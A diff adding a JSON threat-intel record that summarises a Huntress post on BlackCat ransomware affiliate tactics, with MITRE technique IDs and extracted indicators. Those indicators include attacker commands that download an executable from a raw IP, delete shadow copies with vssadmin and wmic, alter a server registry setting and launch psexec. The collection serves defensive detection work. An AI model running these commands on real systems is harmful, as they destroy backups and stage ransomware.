@@ -1,0 +1,62 @@
+{
+ "id": "2024-02-28-huntress-blackcat-ransomware-affiliate-ttps-huntress",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "BlackCat Ransomware Affiliate TTPs | Huntress",
+ "url": "https://www.huntress.com/blog/blackcat-ransomware-affiliate-ttps",
+ "published": "2024-02-28",
+ "summary": "This blog post provides a detailed look at the TTPs of a ransomware affiliate operator. In this case, the endpoint had been moved to another infrastructure (as illustrated by various command lines, and confirmed by the partner), so while Huntress SOC analysts reported the activity to the partner, no Huntress customer was impacted by the ransomware deployment.",
+ "techniques": [
+  "T1190",
+  "T1078.002",
+  "T1059.003",
+  "T1562.001",
+  "T1486",
+  "T1490"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl http://94.131.109.54:6531/iw0pjCKEzADKTMA5Xkv8ZxS6.exe -O",
+   "program": "curl.exe",
+   "section": "Attack Timing"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\iw0pjCKEzADKTMA5Xkv8ZxS6.exe",
+   "section": "Attack Timing"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "vssadmin.exe Delete Shadows /all /quiet",
+   "program": "vssadmin.exe",
+   "section": "Attack Timing"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Parameters /v MaxMpxCt /d 65535 /t REG_DWORD /f",
+   "program": "reg.exe",
+   "section": "Attack Timing"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic.exe Shadowcopy Delete",
+   "program": "wmic.exe",
+   "section": "Attack Timing"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\TEMP\\psexec.exe -nobanner -accepteula \\\\<NetBIOS",
+   "program": "psexec.exe",
+   "section": "Attack Timing"
+  }
+ ]
+}
